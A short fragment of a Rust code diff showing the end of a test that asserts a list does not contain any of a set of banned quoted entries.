+        assert!(!list.contains(&format!("\"{banned}")), "{banned}");
+    }
+}
